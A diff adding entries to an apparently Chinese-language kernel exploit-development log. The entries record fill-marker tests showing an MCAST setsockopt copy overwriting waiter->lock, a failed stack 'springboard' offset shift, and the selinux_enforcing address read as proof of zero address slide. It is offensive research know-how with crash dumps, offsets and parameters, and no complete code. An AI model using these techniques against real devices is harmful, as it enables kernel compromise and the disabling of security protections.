@@ -4434,3 +4434,34 @@ gsr（do_ip_setsockopt 里的 264B 拷贝）  = SP0 - 0x230
 3) 循环内零 syscall/零 printf（我们已满足：mark 全部关闭）
 验证点：crash 的 x0(lock) 是否为 0x5b5b…（覆盖确认）→ 再换成真实 payload
 ```
+
+## A317–A319（round 1080）：MCAST 覆盖 waiter 确认；springboard **无净位移**
+
+### A317 填充标记实验：MCAST 的 264B 拷贝确实压到 waiter->lock
+```
+参数：G12_SPRING=1 G12_SOFF=0xa0 G12_BUF_OFF=0x3c40 G12_FILL=0x5b5b5b5b5b5b5b5b
+      G12_STAMP_REPEAT=1 G12_TRIG_N=1
+原始：
+  pc : _raw_spin_trylock+0x1c/0xa0
+  x0 : 5b5b5b5b5b5b5b5b      ← waiter->lock 读到我们填的标记
+  x3 : 5b5b5b5b5b5b5b5b
+  Kernel panic - not syncing: Fatal exception
+⇒ 覆盖成立（MCAST 264B 能到 waiter->lock）
+```
+
+### A318 ★ springboard 没有产生位移（soff=0xa0 反而把 payload 推到 waiter 下方 0x20）
+```
+SOFF=0xa0 + FILL 标记：x0 仍是 0x5b5b…（说明 waiter+0x38 落在 payload **没写**的 buf+0xb8）
+   ⇒ 实际仍是 waiter = gsr + 0x80（springboard 帧没有反映到 do_ip_setsockopt 的深度）
+SOFF=0x80 + FILL 标记：x0 = ffffff8029dc3ce0（waiter）  x1 = …3d10  x3 = …3d00  x9 = ffffff800a4e5200
+   ⇒ payload 落到正确位置（erase 用 base+0x100 的默认假锁）
+⇒ 结论：**我们的 MCAST 几何固定为 0x80**，family 字段压在 waiter+0x08（rb_right）的结构性限制
+  无法用 springboard 绕开（至少 noinline+0x20 局部数组这个写法不改变深度）
+```
+
+### A319 附带观察
+```
+KP 里 x9 = ffffff800a4e5200 = selinux_enforcing（链接地址，slide=0 再次佐证）
+⇒ 说明某条默认 payload 路径确实把这个地址带进了寄存器（历史上 KP1613 的受控写正是它）
+⇒ 它所在页是只读（RKP）⇒ 不能作为写目标；但可作为"slide=0 已确认"的旁证
+```
